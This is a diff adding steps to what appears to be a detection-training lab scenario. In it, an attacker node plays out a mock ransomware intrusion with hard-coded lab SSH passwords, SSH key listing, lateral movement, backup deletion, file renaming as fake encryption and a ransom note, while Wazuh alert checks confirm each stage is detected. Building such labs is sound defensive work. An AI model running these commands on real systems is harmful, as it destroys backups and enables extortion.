@@ -1,5 +1,186 @@
 {
-  "steps": [],
+  "steps": [
+    {
+      "title": "Scan from the attacker",
+      "on_node": "attacker",
+      "command": "nmap -Pn -p 22 exposed-app",
+      "verify": {
+        "kind": "exec",
+        "command": "nmap -Pn -p 22 exposed-app 2>&1 | grep -E 'open'",
+        "on_node": "attacker"
+      }
+    },
+    {
+      "title": "Confirm the svcuser password works",
+      "on_node": "attacker",
+      "command": "sshpass -p 'LabWeak!2026' ssh -o StrictHostKeyChecking=no svcuser@exposed-app 'id; hostname'",
+      "verify": {
+        "kind": "exec",
+        "command": "sshpass -p 'LabWeak!2026' ssh -o StrictHostKeyChecking=no svcuser@exposed-app 'hostname' 2>&1 | grep exposed-app",
+        "on_node": "attacker"
+      }
+    },
+    {
+      "title": "See the login in Wazuh",
+      "on_node": "wazuh-manager",
+      "command": "grep '\"id\":\"5715\"' /var/ossec/logs/alerts/alerts.json | grep '\"name\":\"exposed-app\"' | tail -n 1",
+      "verify": {
+        "kind": "exec",
+        "command": "grep '\"id\":\"5715\"' /var/ossec/logs/alerts/alerts.json | grep '\"name\":\"exposed-app\"' | grep -q 'svcuser'",
+        "on_node": "wazuh-manager"
+      }
+    },
+    {
+      "title": "Drop a stand-in remote-control binary",
+      "on_node": "attacker",
+      "command": "sshpass -p 'LabWeak!2026' ssh -o StrictHostKeyChecking=no svcuser@exposed-app 'echo stand-in > /home/svcuser/remote-tool.bin && chmod +x /home/svcuser/remote-tool.bin'",
+      "verify": {
+        "kind": "file",
+        "path": "/home/svcuser/remote-tool.bin",
+        "on_node": "exposed-app"
+      }
+    },
+    {
+      "title": "See the new binary in Wazuh",
+      "on_node": "wazuh-manager",
+      "command": "grep '\"id\":\"554\"' /var/ossec/logs/alerts/alerts.json | grep '\"name\":\"exposed-app\"' | tail -n 1",
+      "verify": {
+        "kind": "exec",
+        "command": "grep '\"id\":\"554\"' /var/ossec/logs/alerts/alerts.json | grep '\"name\":\"exposed-app\"' | grep -q '/home/svcuser/remote-tool.bin'",
+        "on_node": "wazuh-manager"
+      }
+    },
+    {
+      "title": "Harvest keys and map the network",
+      "on_node": "attacker",
+      "command": "sshpass -p 'LabWeak!2026' ssh -o StrictHostKeyChecking=no svcuser@exposed-app 'ls -la /home/*/.ssh 2>/dev/null; for h in virt-host dc-stand-in; do nc -zv $h 22 2>&1 | head -1; done > /tmp/loot.txt; cat /tmp/loot.txt'",
+      "verify": {
+        "kind": "file",
+        "path": "/tmp/loot.txt",
+        "on_node": "exposed-app"
+      }
+    },
+    {
+      "title": "Jump to the virtualisation host",
+      "on_node": "attacker",
+      "command": "sshpass -p 'LabWeak!2026' ssh -o StrictHostKeyChecking=no svcuser@virt-host 'hostname; id'",
+      "verify": {
+        "kind": "exec",
+        "command": "sshpass -p 'LabWeak!2026' ssh -o StrictHostKeyChecking=no svcuser@virt-host 'hostname' 2>&1 | grep virt-host",
+        "on_node": "attacker"
+      }
+    },
+    {
+      "title": "Jump to the DC stand-in",
+      "on_node": "attacker",
+      "command": "sshpass -p 'LabForge-DC!2026' ssh -o StrictHostKeyChecking=no labadmin@dc-stand-in 'hostname; id'",
+      "verify": {
+        "kind": "exec",
+        "command": "sshpass -p 'LabForge-DC!2026' ssh -o StrictHostKeyChecking=no labadmin@dc-stand-in 'hostname' 2>&1 | grep dc-stand-in",
+        "on_node": "attacker"
+      }
+    },
+    {
+      "title": "Follow the account across servers",
+      "on_node": "wazuh-manager",
+      "command": "grep '\"id\":\"5715\"' /var/ossec/logs/alerts/alerts.json | grep -o '\"agent\":{[^}]*}' | sort | uniq -c",
+      "verify": {
+        "kind": "exec",
+        "command": "for h in exposed-app virt-host dc-stand-in; do grep '\"id\":\"5715\"' /var/ossec/logs/alerts/alerts.json | grep -q \"\\\"name\\\":\\\"$h\\\"\" || exit 1; done",
+        "on_node": "wazuh-manager"
+      }
+    },
+    {
+      "title": "Fill the backup folder",
+      "on_node": "attacker",
+      "command": "sshpass -p 'LabWeak!2026' ssh -o StrictHostKeyChecking=no svcuser@virt-host 'for i in $(seq 1 20); do echo vm > /srv/backups/vm$i.vhdx; done; ls /srv/backups | wc -l'",
+      "verify": {
+        "kind": "exec",
+        "command": "grep '\"id\":\"554\"' /var/ossec/logs/alerts/alerts.json | grep '\"name\":\"virt-host\"' | grep -q '/srv/backups/vm20.vhdx'",
+        "on_node": "wazuh-manager"
+      }
+    },
+    {
+      "title": "Wipe the backups",
+      "on_node": "attacker",
+      "command": "sshpass -p 'LabWeak!2026' ssh -o StrictHostKeyChecking=no svcuser@virt-host 'rm -f /srv/backups/*; ls /srv/backups | wc -l'",
+      "verify": {
+        "kind": "exec",
+        "command": "[ -d /srv/backups ] && [ -z \"$(ls -A /srv/backups)\" ]",
+        "on_node": "virt-host"
+      }
+    },
+    {
+      "title": "See the wiped backups in Wazuh",
+      "on_node": "wazuh-manager",
+      "command": "grep '\"id\":\"100224\"' /var/ossec/logs/alerts/alerts.json | grep '\"name\":\"virt-host\"' | tail -n 1",
+      "verify": {
+        "kind": "exec",
+        "command": "grep '\"id\":\"100224\"' /var/ossec/logs/alerts/alerts.json | grep '\"name\":\"virt-host\"' | grep -q .",
+        "on_node": "wazuh-manager"
+      }
+    },
+    {
+      "title": "Seed some operator documents",
+      "on_node": "attacker",
+      "command": "sshpass -p 'LabWeak!2026' ssh -o StrictHostKeyChecking=no svcuser@virt-host 'for i in 1 2 3 4 5 6 7 8 9 10; do echo \"doc $i\" > /home/svcuser/doc$i.txt; done; ls /home/svcuser/*.txt | wc -l'",
+      "verify": {
+        "kind": "exec",
+        "command": "sshpass -p 'LabWeak!2026' ssh -o StrictHostKeyChecking=no svcuser@virt-host 'ls /home/svcuser/doc*.txt* 2>/dev/null | wc -l' 2>&1 | tr -d ' \\r' | grep -E '^10$'",
+        "on_node": "attacker"
+      }
+    },
+    {
+      "title": "Run the encryption loop",
+      "on_node": "attacker",
+      "command": "sshpass -p 'LabWeak!2026' ssh -o StrictHostKeyChecking=no svcuser@virt-host 'for f in /home/svcuser/*.txt; do mv \"$f\" \"$f.[00000000-11111111].beastgroup\"; done; ls /home/svcuser/*.beastgroup | head'",
+      "verify": {
+        "kind": "exec",
+        "command": "sshpass -p 'LabWeak!2026' ssh -o StrictHostKeyChecking=no svcuser@virt-host 'ls /home/svcuser/*.beastgroup 2>/dev/null | wc -l' 2>&1 | tr -d ' \\r' | grep -E '^[0-9]+$' | grep -v '^0$'",
+        "on_node": "attacker"
+      }
+    },
+    {
+      "title": "Drop the ransom note",
+      "on_node": "attacker",
+      "command": "sshpass -p 'LabWeak!2026' ssh -o StrictHostKeyChecking=no svcuser@virt-host 'cat > /home/svcuser/README.txt <<EOF\nYour files are encrypted.\nContact: ransom-lab@example.invalid\n48 hours to reply, or the price doubles.\nEOF\ncat /home/svcuser/README.txt'",
+      "verify": {
+        "kind": "file",
+        "path": "/home/svcuser/README.txt",
+        "on_node": "virt-host"
+      }
+    },
+    {
+      "title": "See the encryption in Wazuh",
+      "on_node": "wazuh-manager",
+      "command": "grep -E '\"id\":\"10022[12]\"' /var/ossec/logs/alerts/alerts.json | grep -o '\"description\":\"[^\"]*\"' | sort | uniq -c",
+      "verify": {
+        "kind": "exec",
+        "command": "for r in 100221 100222; do grep \"\\\"id\\\":\\\"$r\\\"\" /var/ossec/logs/alerts/alerts.json | grep -q '\"name\":\"virt-host\"' || exit 1; done",
+        "on_node": "wazuh-manager"
+      }
+    },
+    {
+      "title": "Return visit after encryption",
+      "on_node": "attacker",
+      "command": "sshpass -p 'LabWeak!2026' ssh -o StrictHostKeyChecking=no svcuser@virt-host 'touch /tmp/post-impact.marker; date'",
+      "verify": {
+        "kind": "file",
+        "path": "/tmp/post-impact.marker",
+        "on_node": "virt-host"
+      }
+    },
+    {
+      "title": "Find the login after the encryption",
+      "on_node": "wazuh-manager",
+      "command": "grep '\"name\":\"virt-host\"' /var/ossec/logs/alerts/alerts.json | grep -E '\"id\":\"(5715|100221)\"' | grep -o '\"id\":\"\\(5715\\|100221\\)\"'",
+      "verify": {
+        "kind": "exec",
+        "command": "sed -n '/\"id\":\"100221\"/,$p' /var/ossec/logs/alerts/alerts.json | grep '\"id\":\"5715\"' | grep -q '\"name\":\"virt-host\"'",
+        "on_node": "wazuh-manager"
+      }
+    }
+  ],
   "break": {
     "stop": "virt-host"
   }
